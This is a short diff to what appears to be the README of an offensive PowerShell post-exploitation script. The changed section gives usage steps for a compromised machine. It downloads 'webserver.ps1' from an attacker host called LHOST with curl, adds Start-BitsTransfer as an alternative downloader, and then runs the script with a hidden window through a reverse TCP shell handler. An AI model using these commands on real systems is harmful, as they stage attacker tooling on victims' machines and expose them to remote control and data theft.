@@ -59,6 +59,9 @@ If executed with administrator privileges then this cmdlet **add's one firewall 
 
         cmd /c curl http://LHOST/webserver.ps1 -o %tmp%\webserver.ps1
 
+        OR use another diferent downloader like BitsTransfer to upload webserver
+        Start-BitsTransfer -priority foreground -Source http://LHOST/webserver.ps1 -Destination $Env:TMP\webserver.ps1
+
    3º - Now remote execute webserver using the reverse tcp shell (handler prompt)<br />
 
         powershell -W 1 -File "$Env:TMP\webserver.ps1" -SForce 3 -SEnum True
